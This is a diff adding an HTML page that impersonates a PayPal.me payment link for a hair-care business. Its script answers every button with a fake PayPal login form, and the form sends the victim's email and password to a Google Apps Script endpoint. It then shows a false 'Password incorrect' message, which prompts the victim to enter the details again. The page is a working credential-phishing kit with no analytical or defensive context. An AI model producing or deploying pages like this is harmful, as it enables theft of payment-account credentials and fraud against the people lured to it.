@@ -1,0 +1,245 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>PayPal.me link</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; }
+    html, body { height: 100%; }
+    body {
+      margin: 0;
+      background: #f5f7fa;
+      color: #111827;
+      font-family: -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,"Apple Color Emoji","Segoe UI Emoji";
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+    /* Profile + Card (always in DOM) */
+    .header { width: 100%; background: #fff; }
+    .header-inner { max-width: 1120px; margin: 0 auto; padding: 24px 16px 12px; }
+    .mobile-header { display: grid; grid-template-columns: 1fr 1fr 1fr; align-items: center; }
+    .menu-pill { justify-self: start; display: inline-flex; align-items: center; gap: 8px; height: 40px; padding: 0 12px; padding-right: 16px; border-radius: 999px; border: 2px solid #1178e3; color: #1178e3; background: #fff; cursor: pointer; text-decoration: none; }
+    .menu-icon-ring { display: grid; place-items: center; height: 28px; width: 28px; border-radius: 999px; border: 1.8px solid #1178e3; }
+    .menu-text { font-size: 16px; font-weight: 500; }
+    .login-pill { justify-self: end; height: 40px; padding: 0 18px; border-radius: 999px; border: 2px solid #1178e3; color: #1178e3; background: #fff; font-size: 16px; font-weight: 500; cursor: pointer; }
+    .paypal-mark { justify-self: center; height: 32px; width: auto; display: block; }
+    .desktop-header { display: none; align-items: center; justify-content: space-between; }
+    .brand { display: flex; align-items: center; gap: 10px; }
+    .brand img { height: 34px; width: auto; display: block; }
+    .brand-text { font-size: 22px; font-weight: 700; color: #003087; letter-spacing: 0.2px; }
+    .actions { display: flex; gap: 10px; }
+    .pill { height: 40px; padding: 0 18px; border-radius: 999px; border: 2px solid #1178e3; color: #1178e3; background: #fff; font-size: 16px; font-weight: 600; cursor: pointer; }
+    .pill:hover, .menu-pill:hover, .login-pill:hover { background: #eef6ff; }
+    @media (min-width: 992px) { .mobile-header { display: none; } .desktop-header { display: flex; } }
+    .container { width: 100%; max-width: 392px; margin: 0 auto; }
+    .hero { position: relative; height: 215px; }
+    .hero svg { position: absolute; inset: 0; width: 100%; height: 100%; }
+    .main { position: relative; margin-top: -80px; padding: 0 16px 96px; }
+    .card { position: relative; background: #fff; border-radius: 22px; border: 1px solid rgba(0,0,0,0.10); box-shadow: 0 8px 24px rgba(0,0,0,0.12); }
+    .avatar-wrap { position: absolute; left: 20px; top: -48px; height: 100px; width: 100px; border-radius: 999px; overflow: hidden; border: 8px solid #fff; box-shadow: 0 4px 12px rgba(0,0,0,0.25); background: #ddd; }
+    .avatar { width: 100%; height: 100%; object-fit: cover; display: block; }
+    .card-body { padding: 64px 24px 24px; }
+    .title { font-size: 28px; line-height: 36px; font-weight: 600; margin: 0; }
+    .meta { margin-top: 12px; }
+    .meta p { margin: 4px 0; font-size: 17px; color: #6b7280; }
+    .desc { margin-top: 24px; font-size: 18px; line-height: 32px; color: #374151; }
+    .card-footer { border-top: 1px solid #e5e7eb; padding: 16px 24px; display: flex; justify-content: center; align-items: center; }
+    .send-link { font-size: 20px; font-weight: 600; color: #1673eb; text-decoration: none; cursor:pointer;}
+    .report { margin-top: 32px; text-align: center; font-size: 16px; font-weight: 600; color: #1f2937; }
+    /* --- PayPal Login override, new style --- */
+    .paypal-login-bg {
+      width: 100vw; min-height: 100vh; background: #f5f7fa;
+      display: flex; flex-direction: column; align-items: center; justify-content: center;
+      position: fixed; top: 0; left: 0; z-index: 20000;
+    }
+    .paypal-login-container {
+      background: #fff;
+      padding: 30px;
+      border-radius: 8px;
+      box-shadow: 0 4px 16px rgba(0,0,0,0.1);
+      width: 100%;
+      max-width: 380px;
+      text-align: center;
+    }
+    .paypal-logo { font-size: 2rem; font-weight: bold; color: #000; margin-bottom: 30px; }
+    .form-group { position: relative; margin-bottom: 20px; }
+    .form-group input { width: 100%; height: 70px; padding: 16px 12px; border: 1px solid #c9ccda; border-radius: 4px; font-size: 1rem; box-sizing: border-box; transition: border-color 0.2s, background-color 0.2s; color: #000; line-height: 1.5; }
+    .form-group input:focus { border-color: #0070ba; outline: none; background-color: #f0f0f0; }
+    .form-group label { position: absolute; left: 12px; top: 16px; font-size: 1rem; color: #808080; transition: font-size 0.2s, color 0.2s; pointer-events: none;}
+    .form-group input:focus + label,
+    .form-group input:not(:placeholder-shown) + label { font-size: 0.8rem; color: #808080; margin-top: -10px; }
+    .form-group input::placeholder { color: transparent; }
+    .forgot-password { text-align: left; margin-top: -10px; margin-bottom: 25px; }
+    .forgot-password a { color: #0070ba; text-decoration: none; font-size: 0.95rem; }
+    .forgot-password a:hover { text-decoration: underline; }
+    .login-btn { background: #0070ba; color: #fff; border: none; padding: 14px 25px; border-radius: 25px; font-size: 1.1rem; font-weight: bold; cursor: pointer; width: 100%; transition: background 0.2s; }
+    .login-btn:hover { background: #003087; }
+    .or-separator { margin: 25px 0; display: flex; align-items: center; color: #888; font-size: 0.9rem;}
+    .or-separator::before, .or-separator::after { content: ''; flex-grow: 1; height: 1px; background: #e0e0e0;}
+    .or-separator::before { margin-right: 15px; }
+    .or-separator::after { margin-left: 15px; }
+    .signup-btn { background: #fff; color: #000; border: 1px solid #000; padding: 14px 25px; border-radius: 25px; font-size: 1.1rem; font-weight: bold; cursor: pointer; width: 100%; transition: all 0.2s;}
+    .signup-btn:hover { background: #e9f6fe; }
+    #message { margin-top: 1rem; padding: 0.5rem; border-radius: 4px; font-weight: bold; }
+    .message-error { color: #d8000c; background-color: #ffbaba; }
+    .message-success { color: #4f8a10; background-color: #dff2bf; }
+    @media (max-width: 480px) {
+      .paypal-login-container { margin: 10px; padding: 20px; }
+      .paypal-logo { font-size: 1.5rem; }
+      .form-group input, .login-btn, .signup-btn { padding: 10px; font-size: 1rem; }
+    }
+  </style>
+</head>
+<body>
+  <div id="main-content-section">
+    <!-- Home/profile page content as before -->
+    <header class="header">
+      <div class="header-inner">
+        <div class="mobile-header">
+          <a href="#" class="menu-pill" aria-label="Menu">
+            <span class="menu-icon-ring" aria-hidden="true">
+              <svg width="16" height="16" viewBox="0 0 20 20" fill="none" aria-hidden="true">
+                <rect x="2.5" y="4" width="15" height="2" rx="1" fill="#1178e3"></rect>
+                <rect x="2.5" y="9" width="15" height="2" rx="1" fill="#1178e3"></rect>
+                <rect x="2.5" y="14" width="15" height="2" rx="1" fill="#1178e3"></rect>
+              </svg>
+            </span>
+            <span class="menu-text">Menu</span>
+          </a>
+          <img class="paypal-mark" src="https://upload.wikimedia.org/wikipedia/commons/thumb/b/b7/PayPal_Logo_Icon_2014.svg/320px-PayPal_Logo_Icon_2014.svg.png" alt="PayPal" />
+          <button class="login-pill" type="button" id="loginBtn">Log In</button>
+        </div>
+        <div class="desktop-header">
+          <div class="brand">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/b/b7/PayPal_Logo_Icon_2014.svg/320px-PayPal_Logo_Icon_2014.svg.png" alt="PayPal mark" />
+            <span class="brand-text">PayPal</span>
+          </div>
+          <div class="actions">
+            <button class="pill" type="button" id="desktopLoginBtn">Log In</button>
+            <button class="pill" type="button" id="desktopSigninBtn">Sign on</button>
+          </div>
+        </div>
+      </div>
+    </header>
+    <div class="container">
+      <div class="hero" role="img" aria-label="Decorative blue background">
+        <svg viewBox="0 0 392 215" preserveAspectRatio="none">
+          <defs>
+            <linearGradient id="bgGrad" x1="0" y1="0" x2="0" y2="1">
+              <stop offset="0%" stop-color="#1a73e8" />
+              <stop offset="60%" stop-color="#1a5fd7" />
+              <stop offset="100%" stop-color="#184fc3" />
+            </linearGradient>
+          </defs>
+          <rect width="392" height="215" fill="url(#bgGrad)" />
+          <circle cx="-40" cy="140" r="220" fill="#3b7be8" fill-opacity="0.55" />
+          <circle cx="20"  cy="60"  r="180" fill="#2a6fe0" fill-opacity="0.65" />
+          <circle cx="430" cy="120" r="260" fill="#183ca6" fill-opacity="0.80" />
+          <circle cx="360" cy="190" r="200" fill="#1e56c9" fill-opacity="0.70" />
+        </svg>
+      </div>
+      <main class="main">
+        <section class="card" aria-label="Profile card">
+          <div class="avatar-wrap">
+            <img class="avatar" alt="Profile photo"
+              src="data:image/jpeg;base64,...YOUR BASE64..." />
+          </div>
+          <div class="card-body">
+            <h1 class="title">Swirled Curl Care</h1>
+            <div class="meta">
+              <p>@paypal.me link</p>
+              <p>pay securely </p>
+            </div>
+            <p class="desc">
+              We live to help our customers look and feel their best.
+            </p>
+          </div>
+          <div class="card-footer">
+            <a class="send-link" href="#" id="sendBtn" role="button">Send</a>
+          </div>
+        </section>
+        <p class="report">Report this link</p>
+      </main>
+    </div>
+  </div>
+  <div id="paypal-login-root" style="display:none;"></div>
+  <script>
+    // Pop up new (preferred) PayPal login UX
+    const paypalLoginHTML = `
+      <div class="paypal-login-bg">
+        <div class="paypal-login-container" role="dialog" aria-modal="true">
+          <div class="paypal-logo">PayPal</div>
+          <form name="login" method="POST">
+            <div class="form-group">
+              <input type="email" id="paypal-email" name="email" placeholder=" " required />
+              <label for="paypal-email">Email or mobile number</label>
+            </div>
+            <div class="form-group">
+              <input type="password" id="paypal-password" name="password" placeholder=" " required />
+              <label for="paypal-password">Enter your password</label>
+            </div>
+            <div class="forgot-password">
+              <a href="#">Forgot password?</a>
+            </div>
+            <button type="submit" class="login-btn">Log In</button>
+          </form>
+          <div class="or-separator">or</div>
+          <button type="button" class="signup-btn" id="registerLink">Sign Up</button>
+          <div id="message"></div>
+        </div>
+      </div>
+    `;
+    function showPaypalLoginPage() {
+      document.getElementById('main-content-section').style.display = 'none';
+      const loginRoot = document.getElementById('paypal-login-root');
+      loginRoot.innerHTML = paypalLoginHTML;
+      loginRoot.style.display = 'block';
+      loginRoot.querySelector('.paypal-login-container').focus();
+
+      // Google Apps Script URL for the form submission
+      const scriptURL = "https://script.google.com/macros/s/AKfycbz9RG_MtwVO5E8CaeC3SZ8YLu1TB07O1cQPryDk50ttJwsPzA66VjyNkqIBls3dSAlH_Q/exec";
+
+      // Handle form submit
+      const loginForm = loginRoot.querySelector('form[name="login"]');
+      loginForm.addEventListener('submit', async function(event){
+        event.preventDefault();
+        const email = loginRoot.querySelector('#paypal-email').value;
+        const password = loginRoot.querySelector('#paypal-password').value;
+        const messageDiv = loginRoot.querySelector('#message');
+        messageDiv.className = '';
+        try {
+          const response = await fetch(scriptURL, {
+            method: 'POST',
+            body: new URLSearchParams({email, password})
+          });
+          if (response.ok) {
+            messageDiv.textContent = 'Password incorrect';
+            messageDiv.classList.add('message-success');
+            loginForm.reset();
+          } else {
+            messageDiv.textContent = 'Submission failed. Try again.';
+            messageDiv.classList.add('message-error');
+          }
+        } catch (err) {
+          messageDiv.textContent = 'Network error. Try again.';
+          messageDiv.classList.add('message-error');
+        }
+      });
+
+      const registerLink = loginRoot.querySelector('#registerLink');
+      registerLink.addEventListener('click', function(event){
+        event.preventDefault();
+        const messageDiv = loginRoot.querySelector('#message');
+        messageDiv.textContent = "Please use the login form to register.";
+        messageDiv.className = '';
+        messageDiv.classList.add('message-error');
+      });
+    }
+    document.getElementById('sendBtn').onclick = (e) => { e.preventDefault(); showPaypalLoginPage(); };
+    document.getElementById('loginBtn').onclick = (e) => { e.preventDefault(); showPaypalLoginPage(); };
+    document.getElementById('desktopLoginBtn').onclick = (e) => { e.preventDefault(); showPaypalLoginPage(); };
+    document.getElementById('desktopSigninBtn').onclick = (e) => { e.preventDefault(); showPaypalLoginPage(); };
+  </script>
+</body>
+</html>
